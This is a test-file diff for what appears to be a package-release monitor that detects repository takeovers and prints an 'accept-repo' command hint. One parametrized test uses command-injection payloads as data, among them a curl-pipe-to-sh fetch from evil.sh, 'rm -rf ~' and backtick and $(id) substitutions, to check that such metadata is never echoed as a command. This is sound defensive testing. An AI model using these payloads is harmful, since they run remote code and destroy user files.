@@ -774,3 +774,48 @@ def test_the_takeover_level_does_not_depend_on_the_evidence_text(monkeypatch):
     soft: set[int] = set()
     rules.check(doc, [], None, None, soft)
     assert soft == {0}
+
+
+# ---------- review fixes: the hint is never a shell command from record text; F1 to F3 ----------
+
+NOT_SHOWN = "repository text not shown as a command; see the receipt"
+
+
+@pytest.mark.parametrize("payload", ["a/b;curl${IFS}evil.sh|sh", "a/$(id)", "x/y && rm -rf ~",
+                                     "git@evil.com:x/y`id`"])
+def test_the_hint_never_prints_record_text_as_a_command(payload):
+    doc = _series_doc([("1.0.0", A), ("1.0.1", A), ("1.0.2", payload)])
+    state = {"target": "1.0.1", "versions": ["1.0.0", "1.0.1"], "flagged": [], "judged": ["1.0.0", "1.0.1"]}
+    flags = [f for f in rules.check(doc, ALLTAGS, state) if f["rule"] == "repository_changed"]
+    assert flags and flags[0]["evidence"][1] == NOT_SHOWN
+    assert not any("accept-repo" in e for e in flags[0]["evidence"])
+
+
+def test_a_clean_repository_prints_a_quoted_command():
+    assert rules._accept_hint("my-watch", "attacker1/pkg").endswith("accept-repo my-watch attacker1/pkg")
+    assert rules._accept_hint("my-watch", "gitlab.com/a/b").endswith("accept-repo my-watch gitlab.com/a/b")
+    assert rules._accept_hint("w w", "a/b") == NOT_SHOWN
+
+
+@pytest.mark.parametrize("spec", [
+    [("1.0.0", A), ("1.0.1", ""), ("1.0.2", ""), ("1.0.3", A)],    # F1: the base names none
+    [("1.0.0", ""), ("1.0.1", A), ("1.0.2", A)],                    # F2: the predecessor names none
+    [("1.0.0", ""), ("1.0.1", ""), ("1.0.2", "")],                  # F3: neither names one
+], ids=["F1", "F2", "F3"])
+def test_a_takeover_needs_both_the_base_and_its_predecessor_to_name_a_repository(spec):
+    doc = _series_doc(spec)
+    doc["versions"] = {k: {kk: vv for kk, vv in m.items() if not (kk == "repository" and not vv)}
+                       for k, m in doc["versions"].items()}
+    assert rules._takeover(doc, spec[-1][0]) == []
+
+
+def test_a_kept_accepted_repository_must_be_a_non_empty_string(world, monkeypatch):
+    config.set_value("demo_repo", DEMO)
+    world.record = _series_doc([("1.0.0", A), ("1.0.1", A)])
+    world.tags = [f"v1.0.{i}" for i in range(4)]
+    for i, bad in enumerate(("", "  ", 7, ["x"])):
+        monkeypatch.setenv("PAGELOG_NOW", f"2026-11-28T1{i}:40:00Z")
+        _state({"target": "1.0.0", "rules": [], "versions": ["1.0.0"], "flagged": [], "judged": ["1.0.0"],
+                "accepted_repository": bad})
+        release.dispatch(W)
+        assert "accepted_repository" not in _saved(world), bad
